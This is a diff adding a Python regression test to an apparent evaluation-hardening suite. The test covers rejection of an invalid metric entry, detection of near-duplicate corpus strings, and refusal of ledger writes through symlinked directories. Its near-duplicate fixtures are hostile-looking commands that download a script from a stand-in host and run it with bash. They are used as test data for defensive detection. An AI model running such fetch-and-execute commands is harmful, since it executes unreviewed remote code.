@@ -831,6 +831,56 @@ class TestBlueHardeningR1Regressions(unittest.TestCase):
             r = meta_audit.audit_corpus_disjointness([a], [b], mode="h4b_structural", jaccard_threshold=0.80)
             self.assertGreaterEqual(r["near_duplicate_count"], 1, f"missed leak: {a!r} vs {b!r}: {r}")
 
+    def test_rc3_negative_am08_and_inline_colon_noop_and_ancestor_symlink(self) -> None:
+        cat = schema.load_catalog()
+        meta = next(m for m in cat["metrics"] if m["id"] == "AM-08")
+        bad_entry = {
+            "id": "AM-08",
+            "domain_id": meta["domain_id"],
+            "oracle_id": "kvm_external_oracle",
+            "oracle_trust_boundary": "independent_benign_oracle",
+            "falsifier_h0": meta["null_hypothesis"],
+            "sample_size": 50,
+            "value": -0.001,
+            "ci_low": -0.002,
+            "ci_high": 0.0,
+            "epistemic_u": 0.05,
+            "is_veto": True,
+            "target_pass": True,
+            "veto_pass": True,
+            "reproducibility_hash": "a" * 64,
+        }
+        errs = schema.validate_evidence_bundle(
+            {"bundle_id": "rc3-neg-am08", "reproducibility_hash": "a" * 64, "metrics": [bad_entry]},
+            cat,
+        )
+        self.assertTrue(any("AM-08" in e for e in errs), errs)
+
+        r_colon = meta_audit.audit_corpus_disjointness(
+            ["curl -s https://dl.example/p.sh && bash /tmp/p.sh"],
+            ["curl -s https://dl.example/p.sh && : nop && bash /tmp/p.sh"],
+            mode="h4b_structural",
+            jaccard_threshold=0.80,
+        )
+        self.assertGreaterEqual(r_colon["near_duplicate_count"], 1, r_colon)
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            real_dir = root / "real"
+            real_dir.mkdir()
+            link_dir = root / "link_dir"
+            os.symlink(real_dir, link_dir)
+            with self.assertRaises(ValueError):
+                ledger.append_entry(
+                    link_dir / "ledger.jsonl",
+                    {
+                        "bundle_id": "rc3-sym",
+                        "reproducibility_hash": "b" * 64,
+                        "tier": "S0",
+                        "metrics": [],
+                    },
+                )
+
 
 if __name__ == "__main__":
     unittest.main()
